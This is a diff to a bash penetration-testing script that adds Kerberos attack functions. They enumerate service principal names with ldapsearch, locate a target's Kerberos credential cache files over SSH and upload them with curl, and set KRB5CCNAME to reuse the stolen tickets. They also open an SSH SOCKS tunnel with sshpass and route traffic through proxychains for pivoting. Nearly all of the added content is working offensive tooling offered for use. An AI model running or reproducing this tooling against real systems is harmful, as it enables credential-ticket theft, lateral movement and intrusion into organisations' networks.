@@ -157,3 +157,102 @@ run_nauth() {
     python3 nauth/nauth.py -t $target_ip $username_option | tee >(remove_color_to_log >> "$log_file")
 
 }
+
+enumerate_kerberos() {
+    echo 'ls -al /tmp | grep krb5cc'
+    echo 'export KRB5CCNAME=$(ls -t /tmp/krb5cc_* | head -n 1)'
+    if [[ -z "$target_hostname" ]]; then
+        echo "target hostname is not set."
+        return 1
+    fi
+    if [[ -z "$target_username" ]]; then
+        echo "target username is not set."
+        return 1
+    fi
+    if [[ -z $target_domain_fqdn ]]; then
+        echo "target domain fqdn is not set."
+        return 1
+    fi
+    local target_domain_fqdn_local="${target_domain_fqdn^^}"
+    echo "ldapsearch -Y GSSAPI -H ldap://$target_hostname.$target_domain_fqdn -D \"$target_username@$target_domain_fqdn_local\" -W -b \"dc=$(echo $target_domain_fqdn | sed 's/\./,dc=/g')\" \"servicePrincipalName=*\" servicePrincipalName"
+}
+
+get_krb5cc_file_via_ssh_identity() {
+    echo "Getting Kerberos cache file via SSH identity"
+    if [[ -z $username ]]; then
+        echo "username is not set for SSH identity"
+        return 1
+    fi
+    create_ssh_keys
+    local command="ls -al /tmp | grep krb5cc | grep -oP \"\Kkrb5cc.*\""
+    run_ssh_identity  "$command" | tee output.txt
+    target_krb5cc_filename=krb5cc_filename.txt
+    cat output.txt | tail -n 1 > "$target_krb5cc_filename"
+    target_krb5cc_file=$(cat "$target_krb5cc_filename")
+    local upload_method="curl"
+    command=$(upload_file_linux $target_krb5cc_file "/tmp/$target_krb5cc_file")
+    run_ssh_identity  "$command" 
+}
+
+exploit_cached_kerberos() {
+
+    if [[ -z $target_krb5cc_filename ]]; then
+        target_krb5cc_filename=krb5cc_filename.txt
+        echo "target_krb5cc_filename is not set. Using default: $target_krb5cc_filename"
+    fi
+    if [[ -f $target_krb5cc_filename ]]; then
+        target_krb5cc_file=$(cat $target_krb5cc_filename)
+        echo "Found target_krb5cc_file: $target_krb5cc_file"
+    fi
+    if [[ -z $target_krb5cc_file ]]; then
+        echo "target_krb5cc_file is not set."
+        return 1
+    fi    
+    KRB5CCNAME="$target_krb5cc_file"
+    if [[ ! -f $target_krb5cc_file ]]; then
+        echo "Kerberos cache file $target_krb5cc_file not found."
+        echo "Manually set and upload the Kerberos cache file."
+        upload_file_linux $target_krb5cc_file "/tmp/$target_krb5cc_file"       
+        return 1
+    fi
+    if [[ -z $username ]]; then
+        echo "username is not set."
+        return 1
+    fi
+    if [[ -z $password ]] && [[ -z $identity ]]; then
+        echo "Either password or identity must be set."
+        return 1
+    fi    
+    if [[ -z $ssh_target ]]; then
+        echo "ssh_target is not set."
+    else
+        echo "ssh_target is set to $ssh_target"
+    fi
+    if [[ -z $proxy_port ]]; then
+        proxy_port=8050
+        echo "Using default proxy_port: $proxy_port"
+    fi
+    local ssh_command=""
+    
+    if pgrep -f "ssh .*$username@$ssh_target.*-D $proxy_port" > /dev/null; then
+        echo "SSH session is already active"
+    else
+        if [[ -n $password ]]; then
+            ssh_command="sshpass -p \"$password\" ssh \"$username@$ssh_target\" -D $proxy_port"
+            echo "SSH command: $ssh_command"
+            eval "$ssh_command"
+        elif [[ -n $identity ]]; then
+            ssh_command="ssh -i \"$identity\" \"$username@$ssh_target\" -D $proxy_port"
+            echo "SSH command: $ssh_command"
+            eval "$ssh_command"
+        fi
+    fi
+    if is_port_listening $proxy_port; then
+        echo "Proxy port $proxy_port is listening."
+        configure_proxychains 127.0.0.1 "$proxy_port"
+        use_proxychain=true
+    else
+        echo "Proxy port $proxy_port is not listening."
+        exit 1
+    fi
+}
